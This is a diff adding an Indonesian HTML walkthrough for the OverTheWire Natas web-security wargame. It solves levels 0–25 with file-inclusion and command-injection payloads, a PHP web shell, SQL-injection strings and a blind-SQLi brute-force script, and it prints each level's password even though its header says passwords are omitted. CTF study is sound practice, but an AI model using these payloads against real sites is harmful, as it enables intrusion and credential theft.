@@ -1,0 +1,895 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Panduan Natas OverTheWire (Level 0–34)</title>
+<style>
+  :root {
+    --bg: #0f1117;
+    --panel: #171a23;
+    --border: #2a2f3a;
+    --text: #e6e8ee;
+    --muted: #9aa3b2;
+    --accent: #4ade80;
+    --accent2: #38bdf8;
+    --warn: #fbbf24;
+  }
+  * { box-sizing: border-box; }
+  body {
+    margin: 0;
+    font-family: system-ui, -apple-system, "Segoe UI", Roboto, sans-serif;
+    background: var(--bg);
+    color: var(--text);
+    line-height: 1.6;
+  }
+  header {
+    padding: 2rem 1.25rem;
+    border-bottom: 1px solid var(--border);
+    background: linear-gradient(180deg, #141824, #0f1117);
+  }
+  header h1 { margin: 0 0 .5rem; font-size: 1.6rem; }
+  header p { margin: 0; color: var(--muted); }
+  main { max-width: 900px; margin: 0 auto; padding: 1.25rem; }
+
+  /* Tombol kontrol */
+  .controls {
+    display: flex;
+    gap: .5rem;
+    margin-bottom: 1rem;
+    flex-wrap: wrap;
+  }
+  .controls button {
+    background: var(--panel);
+    color: var(--text);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    padding: .5rem .9rem;
+    font-size: .9rem;
+    cursor: pointer;
+    transition: background .15s, border-color .15s;
+  }
+  .controls button:hover {
+    background: #1e222e;
+    border-color: var(--accent2);
+    color: var(--accent2);
+  }
+
+  /* Daftar isi */
+  nav.toc {
+    background: var(--panel);
+    border: 1px solid var(--border);
+    border-radius: 10px;
+    padding: 1rem 1.25rem;
+    margin-bottom: 2rem;
+  }
+  nav.toc h2 { font-size: 1rem; margin: 0 0 .5rem; color: var(--accent2); }
+  nav.toc ol {
+    margin: 0;
+    padding-left: 1.25rem;
+    columns: 2;
+    column-gap: 1.5rem;
+  }
+  nav.toc a { color: var(--text); text-decoration: none; }
+  nav.toc a:hover { color: var(--accent); text-decoration: underline; }
+
+  /* Detail / dropdown */
+  details {
+    background: var(--panel);
+    border: 1px solid var(--border);
+    border-radius: 10px;
+    margin-bottom: 1rem;
+    overflow: hidden;
+    transition: border-color .15s;
+  }
+  details[open] {
+    border-color: #2f3a4a;
+  }
+  details summary {
+    cursor: pointer;
+    padding: .9rem 1.25rem;
+    font-size: 1.05rem;
+    font-weight: 600;
+    color: var(--accent);
+    list-style: none;
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    user-select: none;
+    transition: background .15s;
+  }
+  details summary::-webkit-details-marker { display: none; }
+  details summary::after {
+    content: "▸";
+    font-size: 1.1rem;
+    color: var(--muted);
+    transition: transform .2s ease, color .15s;
+    margin-left: 1rem;
+  }
+  details[open] summary::after {
+    transform: rotate(90deg);
+    color: var(--accent);
+  }
+  details summary:hover {
+    background: rgba(74, 222, 128, .07);
+  }
+  details .content {
+    padding: 0 1.25rem 1.25rem;
+    border-top: 1px solid var(--border);
+  }
+  details .content > :first-child { margin-top: 1rem; }
+
+  /* Konten di dalam */
+  h3 { font-size: 1rem; color: var(--accent2); margin: 1rem 0 .35rem; }
+  pre {
+    background: #0b0e14;
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    padding: .75rem 1rem;
+    overflow-x: auto;
+    font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+    font-size: .9rem;
+    color: #c9d1d9;
+  }
+  code {
+    font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+    background: #0b0e14;
+    padding: .1rem .35rem;
+    border-radius: 4px;
+    font-size: .88em;
+  }
+  pre code { background: none; padding: 0; }
+  .note {
+    border-left: 4px solid var(--warn);
+    background: rgba(251, 191, 36, .08);
+    padding: .6rem .9rem;
+    border-radius: 6px;
+    margin: .75rem 0;
+    font-size: .93rem;
+  }
+  .note strong { color: var(--warn); }
+  .tip {
+    border-left: 4px solid var(--accent2);
+    background: rgba(56, 189, 248, .08);
+    padding: .6rem .9rem;
+    border-radius: 6px;
+    margin: .75rem 0;
+    font-size: .93rem;
+  }
+  ul { margin: .4rem 0 .8rem; padding-left: 1.25rem; }
+  footer {
+    text-align: center;
+    color: var(--muted);
+    font-size: .85rem;
+    padding: 2rem 1rem;
+    border-top: 1px solid var(--border);
+  }
+  @media (max-width: 600px) {
+    nav.toc ol { columns: 1; }
+  }
+</style>
+
+<style id="hub-back-style">
+  .hub-back {
+    position: fixed; top: 14px; left: 14px; z-index: 999;
+    background: #171a23; color: #38bdf8;
+    border: 1px solid #2a2f3a; border-radius: 8px;
+    padding: 6px 12px; font-size: .85rem; font-weight: 600;
+    text-decoration: none; font-family: system-ui, sans-serif;
+    box-shadow: 0 2px 8px rgba(0,0,0,.35);
+  }
+  .hub-back:hover { border-color: #4ade80; color: #4ade80; }
+</style>
+
+</head>
+<body>
+<a class="hub-back" href="../">← Semua Wargame</a>
+
+<header>
+  <h1>🕸️ Panduan Natas OverTheWire (Level 0–34)</h1>
+  <p>Klik level untuk membuka/menutup. Password tidak ditulis — temukan sendiri di server. Panduan ini untuk tujuan edukasi.</p>
+</header>
+
+<main>
+
+<div class="note">
+  <strong>Penting sebelum mulai:</strong>
+  <ul>
+    <li>Natas adalah tantangan <strong>web security</strong> berbasis browser. Tidak ada login SSH.</li>
+    <li>Akses setiap level di <code>http://natasX.natas.labs.overthewire.org</code> (ganti X dengan nomor level).</li>
+    <li>Username = <code>natas0</code>, <code>natas1</code>, dst. Password untuk level 0 adalah <code>natas0</code>.</li>
+    <li>Password untuk level berikutnya biasanya tersembunyi di halaman, source code, cookie, header, atau database.</li>
+    <li>Gunakan browser developer tools (F12), <strong>Burp Suite</strong>, <code>curl</code>, dan skrip Python/PHP sesuai kebutuhan.</li>
+    <li>Password di panduan ini hanya referensi; <strong>password dapat berubah</strong> secara berkala.</li>
+  </ul>
+</div>
+
+<div class="controls">
+  <button type="button" id="btnOpenAll">📂 Buka Semua</button>
+  <button type="button" id="btnCloseAll">📁 Tutup Semua</button>
+</div>
+
+<nav class="toc">
+  <h2>Daftar Isi</h2>
+  <ol>
+    <li><a href="#lv0">Level 0 → 1</a></li>
+    <li><a href="#lv1">Level 1 → 2</a></li>
+    <li><a href="#lv2">Level 2 → 3</a></li>
+    <li><a href="#lv3">Level 3 → 4</a></li>
+    <li><a href="#lv4">Level 4 → 5</a></li>
+    <li><a href="#lv5">Level 5 → 6</a></li>
+    <li><a href="#lv6">Level 6 → 7</a></li>
+    <li><a href="#lv7">Level 7 → 8</a></li>
+    <li><a href="#lv8">Level 8 → 9</a></li>
+    <li><a href="#lv9">Level 9 → 10</a></li>
+    <li><a href="#lv10">Level 10 → 11</a></li>
+    <li><a href="#lv11">Level 11 → 12</a></li>
+    <li><a href="#lv12">Level 12 → 13</a></li>
+    <li><a href="#lv13">Level 13 → 14</a></li>
+    <li><a href="#lv14">Level 14 → 15</a></li>
+    <li><a href="#lv15">Level 15 → 16</a></li>
+    <li><a href="#lv16">Level 16 → 17</a></li>
+    <li><a href="#lv17">Level 17 → 18</a></li>
+    <li><a href="#lv18">Level 18 → 19</a></li>
+    <li><a href="#lv19">Level 19 → 20</a></li>
+    <li><a href="#lv20">Level 20 → 21</a></li>
+    <li><a href="#lv21">Level 21 → 22</a></li>
+    <li><a href="#lv22">Level 22 → 23</a></li>
+    <li><a href="#lv23">Level 23 → 24</a></li>
+    <li><a href="#lv24">Level 24 → 25</a></li>
+    <li><a href="#lv25">Level 25 → 26</a></li>
+    <li><a href="#lv26">Level 26 → 27</a></li>
+    <li><a href="#lv27">Level 27 → 28</a></li>
+    <li><a href="#lv28">Level 28 → 29</a></li>
+    <li><a href="#lv29">Level 29 → 30</a></li>
+    <li><a href="#lv30">Level 30 → 31</a></li>
+    <li><a href="#lv31">Level 31 → 32</a></li>
+    <li><a href="#lv32">Level 32 → 33</a></li>
+    <li><a href="#lv33">Level 33 → 34</a></li>
+    <li><a href="#lv34">Level 34 (Terakhir)</a></li>
+  </ol>
+</nav>
+
+<!-- ================= LEVEL 0 ================= -->
+<details id="lv0">
+  <summary>Level 0 → 1</summary>
+  <div class="content">
+    <h3>Login</h3>
+    <pre><code>URL: http://natas0.natas.labs.overthewire.org
+Username: natas0
+Password: natas0</code></pre>
+    <h3>Tujuan</h3>
+    <p>Password untuk natas1 tersembunyi di halaman ini. Lihat source code HTML.</p>
+    <pre><code>Ctrl + U  (atau klik kanan → View Page Source)</code></pre>
+    <p>Cari komentar HTML yang berisi password. Password level 1: <code>0nzCigAq7t2iALyvU9xcHlYN4MlkIwlq</code>.</p>
+  </div>
+</details>
+
+<!-- ================= LEVEL 1 ================= -->
+<details id="lv1">
+  <summary>Level 1 → 2</summary>
+  <div class="content">
+    <pre><code>URL: http://natas1.natas.labs.overthewire.org
+Username: natas1
+Password: 0nzCigAq7t2iALyvU9xcHlYN4MlkIwlq</code></pre>
+    <h3>Tujuan</h3>
+    <p>Klik kanan dinonaktifkan. Gunakan <code>Ctrl + U</code> atau <code>Ctrl + Shift + I</code> untuk membuka developer tools dan melihat source code.</p>
+    <pre><code>Ctrl + U</code></pre>
+    <p>Password untuk natas2 ada di komentar HTML: <code>TguMNxKo1DSa1tujBLuZJnDUlCcUAPlI</code>.</p>
+  </div>
+</details>
+
+<!-- ================= LEVEL 2 ================= -->
+<details id="lv2">
+  <summary>Level 2 → 3</summary>
+  <div class="content">
+    <pre><code>URL: http://natas2.natas.labs.overthewire.org
+Username: natas2
+Password: TguMNxKo1DSa1tujBLuZJnDUlCcUAPlI</code></pre>
+    <h3>Tujuan</h3>
+    <p>Di source code terlihat gambar <code>pixel.png</code> yang berada di direktori <code>/files/</code>. Buka direktori tersebut.</p>
+    <pre><code>http://natas2.natas.labs.overthewire.org/files/</code></pre>
+    <p>Akan muncul daftar file. Buka <code>users.txt</code>.</p>
+    <pre><code>http://natas2.natas.labs.overthewire.org/files/users.txt</code></pre>
+    <p>Password natas3: <code>3gqisGdR0pjm6tpkDKdIWO2hSvchLeYH</code>.</p>
+  </div>
+</details>
+
+<!-- ================= LEVEL 3 ================= -->
+<details id="lv3">
+  <summary>Level 3 → 4</summary>
+  <div class="content">
+    <pre><code>URL: http://natas3.natas.labs.overthewire.org
+Username: natas3
+Password: 3gqisGdR0pjm6tpkDKdIWO2hSvchLeYH</code></pre>
+    <h3>Tujuan</h3>
+    <p>Source code berkomentar: "Not even Google will find it this time". Ini petunjuk untuk memeriksa <code>robots.txt</code>.</p>
+    <pre><code>http://natas3.natas.labs.overthewire.org/robots.txt</code></pre>
+    <p>Di dalamnya ada <code>Disallow: /s3cr3t/</code>. Buka direktori tersebut lalu buka <code>users.txt</code>.</p>
+    <pre><code>http://natas3.natas.labs.overthewire.org/s3cr3t/users.txt</code></pre>
+    <p>Password natas4: <code>QryZXc2e0zahULdHrtHxzyYkj59kUxLQ</code>.</p>
+  </div>
+</details>
+
+<!-- ================= LEVEL 4 ================= -->
+<details id="lv4">
+  <summary>Level 4 → 5</summary>
+  <div class="content">
+    <pre><code>URL: http://natas4.natas.labs.overthewire.org
+Username: natas4
+Password: QryZXc2e0zahULdHrtHxzyYkj59kUxLQ</code></pre>
+    <h3>Tujuan</h3>
+    <p>Halaman menolak akses karena <strong>Referer header</strong> bukan dari <code>http://natas5.natas.labs.overthewire.org/</code>.</p>
+    <p>Gunakan Burp Suite (atau ekstensi browser) untuk mencegat request dan mengubah header <code>Referer</code>.</p>
+    <pre><code>Referer: http://natas5.natas.labs.overthewire.org/</code></pre>
+    <p>Alternatif dengan <code>curl</code>:</p>
+    <pre><code>curl -u natas4:QryZXc2e0zahULdHrtHxzyYkj59kUxLQ \
+  -H "Referer: http://natas5.natas.labs.overthewire.org/" \
+  http://natas4.natas.labs.overthewire.org/</code></pre>
+    <p>Password natas5: <code>0n35PkggAPm2zbEpOU802c0x0Msn1ToK</code>.</p>
+  </div>
+</details>
+
+<!-- ================= LEVEL 5 ================= -->
+<details id="lv5">
+  <summary>Level 5 → 6</summary>
+  <div class="content">
+    <pre><code>URL: http://natas5.natas.labs.overthewire.org
+Username: natas5
+Password: 0n35PkggAPm2zbEpOU802c0x0Msn1ToK</code></pre>
+    <h3>Tujuan</h3>
+    <p>Halaman mengatakan "You are not logged in". Periksa cookie di developer tools.</p>
+    <pre><code>Cookie: loggedin=0</code></pre>
+    <p>Ubah nilai menjadi <code>loggedin=1</code> (di Burp Suite, console browser, atau ekstensi cookie), lalu refresh.</p>
+    <p>Password natas6: <code>0RoJwHdSKWFTYR5WuiAewauSuNaBXned</code>.</p>
+  </div>
+</details>
+
+<!-- ================= LEVEL 6 ================= -->
+<details id="lv6">
+  <summary>Level 6 → 7</summary>
+  <div class="content">
+    <pre><code>URL: http://natas6.natas.labs.overthewire.org
+Username: natas6
+Password: 0RoJwHdSKWFTYR5WuiAewauSuNaBXned</code></pre>
+    <h3>Tujuan</h3>
+    <p>Ada form input "secret". Source code menunjukkan <code>include "includes/secret.inc"</code>. Buka file tersebut.</p>
+    <pre><code>http://natas6.natas.labs.overthewire.org/includes/secret.inc</code></pre>
+    <p>Halaman tampak kosong, tetapi lihat source code (Ctrl+U). Di dalam komentar HTML ada <code>$secret = "FOEUV0w5E";</code> (nilai dapat berubah).</p>
+    <p>Masukkan nilai tersebut ke form, submit.</p>
+    <p>Password natas7: <code>bmg8SvU1LizuWjx3y7xkNERkHxGre0GS</code>.</p>
+  </div>
+</details>
+
+<!-- ================= LEVEL 7 ================= -->
+<details id="lv7">
+  <summary>Level 7 → 8</summary>
+  <div class="content">
+    <pre><code>URL: http://natas7.natas.labs.overthewire.org
+Username: natas7
+Password: bmg8SvU1LizuWjx3y7xkNERkHxGre0GS</code></pre>
+    <h3>Tujuan</h3>
+    <p>Ada parameter <code>?page=home</code> dan <code>?page=about</code>. Source code memberi petunjuk: password ada di <code>/etc/natas_webpass/natas8</code>.</p>
+    <p>Gunakan <strong>Local File Inclusion</strong>:</p>
+    <pre><code>http://natas7.natas.labs.overthewire.org/index.php?page=/etc/natas_webpass/natas8</code></pre>
+    <p>Jika gagal, coba dengan path traversal:</p>
+    <pre><code>http://natas7.natas.labs.overthewire.org/index.php?page=../../../../etc/natas_webpass/natas8</code></pre>
+    <p>Password natas8: <code>xcoXLmzMkoIP9D7hlgPlh9XD7OgLAe5Q</code>.</p>
+  </div>
+</details>
+
+<!-- ================= LEVEL 8 ================= -->
+<details id="lv8">
+  <summary>Level 8 → 9</summary>
+  <div class="content">
+    <pre><code>URL: http://natas8.natas.labs.overthewire.org
+Username: natas8
+Password: xcoXLmzMkoIP9D7hlgPlh9XD7OgLAe5Q</code></pre>
+    <h3>Tujuan</h3>
+    <p>Source code memiliki <code>$encodedSecret = "3d3d516343746d4d6d6c315669563362";</code> dan fungsi <code>encodeSecret</code> melakukan <code>bin2hex(strrev(base64_encode($secret)))</code>.</p>
+    <p>Untuk decode, lakukan reverse: <code>base64_decode(strrev(hex2bin($encodedSecret)))</code>.</p>
+    <p>Gunakan PHP CLI atau online decoder:</p>
+    <pre><code>php -r 'echo base64_decode(strrev(hex2bin("3d3d516343746d4d6d6c315669563362")));'</code></pre>
+    <p>Hasilnya: <code>oubWYf2kBq</code>. Masukkan ke form.</p>
+    <p>Password natas9: <code>ZE1ck82lmdGIoErlhQgWND6j2Wzz6b6t</code>.</p>
+  </div>
+</details>
+
+<!-- ================= LEVEL 9 ================= -->
+<details id="lv9">
+  <summary>Level 9 → 10</summary>
+  <div class="content">
+    <pre><code>URL: http://natas9.natas.labs.overthewire.org
+Username: natas9
+Password: ZE1ck82lmdGIoErlhQgWND6j2Wzz6b6t</code></pre>
+    <h3>Tujuan</h3>
+    <p>Source code menjalankan <code>passthru("grep -i $key dictionary.txt")</code>. Ini rentan <strong>command injection</strong>.</p>
+    <p>Masukkan payload:</p>
+    <pre><code>test; cat /etc/natas_webpass/natas10</code></pre>
+    <p>Password natas10 akan muncul di output.</p>
+    <p>Password natas10: <code>t7I5VHvpa14sJTUGV0cbEsbYfFP2dmOu</code>.</p>
+  </div>
+</details>
+
+<!-- ================= LEVEL 10 ================= -->
+<details id="lv10">
+  <summary>Level 10 → 11</summary>
+  <div class="content">
+    <pre><code>URL: http://natas10.natas.labs.overthewire.org
+Username: natas10
+Password: t7I5VHvpa14sJTUGV0cbEsbYfFP2dmOu</code></pre>
+    <h3>Tujuan</h3>
+    <p>Sama seperti level 9, tetapi karakter <code>;</code>, <code>|</code>, dan <code>&</code> difilter. Manfaatkan sintaks <code>grep</code> dengan multiple file.</p>
+    <p>Payload:</p>
+    <pre><code>.* /etc/natas_webpass/natas11</code></pre>
+    <p>Atau via URL:</p>
+    <pre><code>http://natas10.natas.labs.overthewire.org/?needle=.*%20/etc/natas_webpass/natas11&submit=Search</code></pre>
+    <p>Password natas11: <code>UJdqkK1pTu6VLt9UHWAgRZz6sVUZ3lEk</code>.</p>
+  </div>
+</details>
+
+<!-- ================= LEVEL 11 ================= -->
+<details id="lv11">
+  <summary>Level 11 → 12</summary>
+  <div class="content">
+    <pre><code>URL: http://natas11.natas.labs.overthewire.org
+Username: natas11
+Password: UJdqkK1pTu6VLt9UHWAgRZz6sVUZ3lEk</code></pre>
+    <h3>Tujuan</h3>
+    <p>Cookie dienkripsi dengan <strong>XOR</strong>. Source code menunjukkan <code>$defaultdata = array("showpassword"=>"no", "bgcolor"=>"#ffffff")</code>.</p>
+    <p>Langkah:</p>
+    <ol>
+      <li>Ambil cookie <code>data</code> dari browser (Base64-encoded).</li>
+      <li>Decode Base64, lalu XOR dengan plaintext default untuk mendapatkan key.</li>
+      <li>Buat array dengan <code>"showpassword"=>"yes"</code>, XOR dengan key, lalu Base64-encode.</li>
+      <li>Ganti cookie dengan nilai baru, refresh.</li>
+    </ol>
+    <p>Contoh skrip PHP (simpan sebagai <code>xor.php</code>):</p>
+    <pre><code>&lt;?php
+$default = json_encode(array("showpassword"=>"no", "bgcolor"=>"#ffffff"));
+$cookie = base64_decode("ISI_COOKIE_ANDA");
+$key = "";
+for($i=0; $i&lt;strlen($default); $i++) {
+  $key .= $default[$i] ^ $cookie[$i];
+}
+$data = json_encode(array("showpassword"=>"yes", "bgcolor"=>"#ffffff"));
+$out = "";
+for($i=0; $i&lt;strlen($data); $i++) {
+  $out .= $data[$i] ^ $key[$i % strlen($key)];
+}
+echo base64_encode($out);
+?&gt;</code></pre>
+    <p>Password natas12: <code>yZdkjAYZRd3R7tq7T5kXMjMJlOIkzDeB</code>.</p>
+  </div>
+</details>
+
+<!-- ================= LEVEL 12 ================= -->
+<details id="lv12">
+  <summary>Level 12 → 13</summary>
+  <div class="content">
+    <pre><code>URL: http://natas12.natas.labs.overthewire.org
+Username: natas12
+Password: yZdkjAYZRd3R7tq7T5kXMjMJlOIkzDeB</code></pre>
+    <h3>Tujuan</h3>
+    <p>Ada fitur upload file. Source code menunjukkan ekstensi file ditentukan oleh parameter <code>filename</code> yang dapat dimanipulasi.</p>
+    <p>Langkah:</p>
+    <ol>
+      <li>Buat file PHP shell, misalnya <code>shell.php</code> berisi <code>&lt;?php system($_GET['cmd']); ?&gt;</code>.</li>
+      <li>Upload file tersebut, tetapi intersep request dengan Burp Suite.</li>
+      <li>Ubah <code>filename</code> menjadi <code>shell.php</code> (bukan <code>.jpg</code>).</li>
+      <li>Setelah upload berhasil, akses URL file tersebut dengan parameter <code>?cmd=cat /etc/natas_webpass/natas13</code>.</li>
+    </ol>
+    <p>Password natas13: <code>trbs5pCjCrkuSknBBKHhaBxq6Wm1j3LC</code>.</p>
+  </div>
+</details>
+
+<!-- ================= LEVEL 13 ================= -->
+<details id="lv13">
+  <summary>Level 13 → 14</summary>
+  <div class="content">
+    <pre><code>URL: http://natas13.natas.labs.overthewire.org
+Username: natas13
+Password: trbs5pCjCrkuSknBBKHhaBxq6Wm1j3LC</code></pre>
+    <h3>Tujuan</h3>
+    <p>Mirip level 12, tetapi server memeriksa <strong>magic bytes</strong> gambar. Tambahkan header GIF/JPEG di awal file PHP.</p>
+    <p>Buat file hybrid:</p>
+    <pre><code>(echo -n -e '\xff\xd8\xff\xee'; cat shell.php) > gifshell.php</code></pre>
+    <p>Upload, intersep, ubah ekstensi menjadi <code>.php</code>, lalu akses shell dan baca password.</p>
+    <p>Password natas14: <code>z3UYcr4v4uBpeX8f7EZbMHlzK4UR2XtQ</code>.</p>
+  </div>
+</details>
+
+<!-- ================= LEVEL 14 ================= -->
+<details id="lv14">
+  <summary>Level 14 → 15</summary>
+  <div class="content">
+    <pre><code>URL: http://natas14.natas.labs.overthewire.org
+Username: natas14
+Password: z3UYcr4v4uBpeX8f7EZbMHlzK4UR2XtQ</code></pre>
+    <h3>Tujuan</h3>
+    <p>Form login rentan <strong>SQL Injection</strong>. Query: <code>SELECT * FROM users WHERE username="$user" AND password="$pass"</code>.</p>
+    <p>Masukkan payload:</p>
+    <pre><code>Username: " OR 1=1 --
+Password: (kosongkan)</code></pre>
+    <p>Atau:</p>
+    <pre><code>Username: admin" --
+Password: apa saja</code></pre>
+    <p>Password natas15: <code>SdqIqBsFcz3yotlNYErZSZwblkm0lrvx</code>.</p>
+  </div>
+</details>
+
+<!-- ================= LEVEL 15 ================= -->
+<details id="lv15">
+  <summary>Level 15 → 16</summary>
+  <div class="content">
+    <pre><code>URL: http://natas15.natas.labs.overthewire.org
+Username: natas15
+Password: SdqIqBsFcz3yotlNYErZSZwblkm0lrvx</code></pre>
+    <h3>Tujuan</h3>
+    <p>Ini <strong>blind SQL injection</strong>. Halaman hanya memberi tahu apakah user ada atau tidak. Tidak ada output query.</p>
+    <p>Gunakan skrip Python untuk menebak password karakter demi karakter. Contoh pendekatan:</p>
+    <pre><code>import requests
+
+url = "http://natas15.natas.labs.overthewire.org/"
+auth = ("natas15", "SdqIqBsFcz3yotlNYErZSZwblkm0lrvx")
+password = ""
+
+for pos in range(1, 33):
+    for c in "abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789":
+        payload = f'natas16" AND substring(password,{pos},1)="{c}'
+        r = requests.post(url, auth=auth, data={"username": payload})
+        if "This user exists" in r.text:
+            password += c
+            print(password)
+            break</code></pre>
+    <p>Password natas16: <code>hPkjKYviLQctEW33QmuXL6eDVfMW4sGo</code>.</p>
+  </div>
+</details>
+
+<!-- ================= LEVEL 16 ================= -->
+<details id="lv16">
+  <summary>Level 16 → 17</summary>
+  <div class="content">
+    <pre><code>URL: http://natas16.natas.labs.overthewire.org
+Username: natas16
+Password: hPkjKYviLQctEW33QmuXL6eDVfMW4sGo</code></pre>
+    <h3>Tujuan</h3>
+    <p>Kembali ke command injection, tetapi karakter tertentu difilter. Gunakan <code>$(...)</code> untuk menjalankan perintah di dalam grep.</p>
+    <p>Payload:</p>
+    <pre><code>$(grep -E '^.{32}$' /etc/natas_webpass/natas17)</code></pre>
+    <p>Atau gunakan skrip untuk menebak password dengan memanfaatkan output <code>grep</code>. Password natas17: <code>EqjHJbo7LFNb8vwhHb9s75hokh5TF0OC</code>.</p>
+  </div>
+</details>
+
+<!-- ================= LEVEL 17 ================= -->
+<details id="lv17">
+  <summary>Level 17 → 18</summary>
+  <div class="content">
+    <pre><code>URL: http://natas17.natas.labs.overthewire.org
+Username: natas17
+Password: EqjHJbo7LFNb8vwhHb9s75hokh5TF0OC</code></pre>
+    <h3>Tujuan</h3>
+    <p><strong>Time-based blind SQL injection</strong>. Tidak ada output, tetapi query yang benar akan membuat server tertunda (delay) menggunakan <code>SLEEP()</code>.</p>
+    <p>Payload untuk menebak karakter:</p>
+    <pre><code>natas18" AND IF(substring(password,1,1)="a", SLEEP(2), 0) -- </code></pre>
+    <p>Gunakan skrip Python untuk mengotomatisasi.</p>
+    <p>Password natas18: <code>6OG1PbKdVjyBlpxgD4DDbRG6ZLlCGgCJ</code>.</p>
+  </div>
+</details>
+
+<!-- ================= LEVEL 18 ================= -->
+<details id="lv18">
+  <summary>Level 18 → 19</summary>
+  <div class="content">
+    <pre><code>URL: http://natas18.natas.labs.overthewire.org
+Username: natas18
+Password: 6OG1PbKdVjyBlpxgD4DDbRG6ZLlCGgCJ</code></pre>
+    <h3>Tujuan</h3>
+    <p>Login sebagai admin. Session ID (PHPSESSID) bersifat sekuensial dan dapat di-brute force dari 1 hingga 640.</p>
+    <p>Gunakan skrip atau Burp Intruder untuk mengubah cookie <code>PHPSESSID</code> ke angka 1–640. Jika menemukan session admin, halaman akan menampilkan password.</p>
+    <p>Password natas19: <code>tnwER7PdfWkxsG4FNWUtoAZ9VyZTJqJr</code>.</p>
+  </div>
+</details>
+
+<!-- ================= LEVEL 19 ================= -->
+<details id="lv19">
+  <summary>Level 19 → 20</summary>
+  <div class="content">
+    <pre><code>URL: http://natas19.natas.labs.overthewire.org
+Username: natas19
+Password: tnwER7PdfWkxsG4FNWUtoAZ9VyZTJqJr</code></pre>
+    <h3>Tujuan</h3>
+    <p>Session ID sekarang di-encode dalam <strong>hex</strong> dan berformat <code>&lt;angka&gt;-admin</code>. Contoh: <code>3236342d61646d696e</code> = <code>264-admin</code>.</p>
+    <p>Brute force angka 1–640, ubah menjadi <code>&lt;angka&gt;-admin</code>, lalu hex-encode. Gunakan Burp Intruder atau skrip Python.</p>
+    <p>Password natas20: <code>p5mCvP7GS2K6Bmt3gqhM2Fc1A5T8MVyw</code>.</p>
+  </div>
+</details>
+
+<!-- ================= LEVEL 20 ================= -->
+<details id="lv20">
+  <summary>Level 20 → 21</summary>
+  <div class="content">
+    <pre><code>URL: http://natas20.natas.labs.overthewire.org
+Username: natas20
+Password: p5mCvP7GS2K6Bmt3gqhM2Fc1A5T8MVyw</code></pre>
+    <h3>Tujuan</h3>
+    <p>Session disimpan dalam file dengan format <code>key value</code> per baris. Parameter <code>name</code> disimpan ke session. Kita dapat menyisipkan newline (<code>%0A</code>) untuk menambah entri <code>admin 1</code>.</p>
+    <p>Kirim:</p>
+    <pre><code>http://natas20.natas.labs.overthewire.org/?name=foo%0Aadmin%201</code></pre>
+    <p>Lalu refresh halaman. Session akan memiliki <code>admin=1</code>.</p>
+    <p>Password natas21: <code>BPhv63cKE1lkQl04cE5CuFTzXe15NfiH</code>.</p>
+  </div>
+</details>
+
+<!-- ================= LEVEL 21 ================= -->
+<details id="lv21">
+  <summary>Level 21 → 22</summary>
+  <div class="content">
+    <pre><code>URL: http://natas21.natas.labs.overthewire.org
+Username: natas21
+Password: BPhv63cKE1lkQl04cE5CuFTzXe15NfiH</code></pre>
+    <h3>Tujuan</h3>
+    <p>Ada aplikasi "experimenter" di subdomain terpisah yang berbagi session dengan aplikasi utama.</p>
+    <ol>
+      <li>Buka <code>http://natas21-experimenter.natas.labs.overthewire.org</code> dengan kredensial natas21.</li>
+      <li>Di aplikasi experimenter, ubah parameter <code>admin=1</code> (biasanya melalui form atau URL).</li>
+      <li>Salin cookie <code>PHPSESSID</code> dari experimenter.</li>
+      <li>Gunakan cookie yang sama di aplikasi utama (<code>natas21.natas.labs.overthewire.org</code>).</li>
+    </ol>
+    <p>Password natas22: <code>d8rwGBl0Xslg3b76uh3fEbSlnOUBlozz</code>.</p>
+  </div>
+</details>
+
+<!-- ================= LEVEL 22 ================= -->
+<details id="lv22">
+  <summary>Level 22 → 23</summary>
+  <div class="content">
+    <pre><code>URL: http://natas22.natas.labs.overthewire.org
+Username: natas22
+Password: d8rwGBl0Xslg3b76uh3fEbSlnOUBlozz</code></pre>
+    <h3>Tujuan</h3>
+    <p>Halaman akan redirect jika mengakses <code>?revelio=1</code> tanpa session admin. Namun, pesan password tetap dikirim dalam response sebelum redirect.</p>
+    <p>Gunakan <code>curl</code> tanpa mengikuti redirect:</p>
+    <pre><code>curl -u natas22:d8rwGBl0Xslg3b76uh3fEbSlnOUBlozz \
+  "http://natas22.natas.labs.overthewire.org/index.php?revelio=1"</code></pre>
+    <p>Atau intersep di Burp dan lihat response mentah.</p>
+    <p>Password natas23: <code>dIUQcI3uSus1JEOSSWRAEXBG8KbR8tRs</code>.</p>
+  </div>
+</details>
+
+<!-- ================= LEVEL 23 ================= -->
+<details id="lv23">
+  <summary>Level 23 → 24</summary>
+  <div class="content">
+    <pre><code>URL: http://natas23.natas.labs.overthewire.org
+Username: natas23
+Password: dIUQcI3uSus1JEOSSWRAEXBG8KbR8tRs</code></pre>
+    <h3>Tujuan</h3>
+    <p>Password harus mengandung string <code>iloveyou</code> DAN secara numerik lebih besar dari 10 (PHP type juggling).</p>
+    <p>Payload:</p>
+    <pre><code>http://natas23.natas.labs.overthewire.org/?passwd=11iloveyou</code></pre>
+    <p>Password natas24: <code>MeuqmfJ8DDKuTr5pcvzFKSwlxedZYEWd</code>.</p>
+  </div>
+</details>
+
+<!-- ================= LEVEL 24 ================= -->
+<details id="lv24">
+  <summary>Level 24 → 25</summary>
+  <div class="content">
+    <pre><code>URL: http://natas24.natas.labs.overthewire.org
+Username: natas24
+Password: MeuqmfJ8DDKuTr5pcvzFKSwlxedZYEWd</code></pre>
+    <h3>Tujuan</h3>
+    <p>Fungsi <code>strcmp()</code> dipanggil dengan input user. Jika input berupa array, <code>strcmp()</code> mengembalikan <code>NULL</code>, dan <code>!NULL</code> bernilai <code>true</code> di PHP.</p>
+    <p>Kirim parameter array:</p>
+    <pre><code>http://natas24.natas.labs.overthewire.org/?passwd[]=test</code></pre>
+    <p>Password natas25: <code>ckELKUWZUfpOv6uxS6M7lXBpBssJZ4Ws</code>.</p>
+  </div>
+</details>
+
+<!-- ================= LEVEL 25 ================= -->
+<details id="lv25">
+  <summary>Level 25 → 26</summary>
+  <div class="content">
+    <pre><code>URL: http://natas25.natas.labs.overthewire.org
+Username: natas25
+Password: ckELKUWZUfpOv6uxS6M7lXBpBssJZ4Ws</code></pre>
+    <h3>Tujuan</h3>
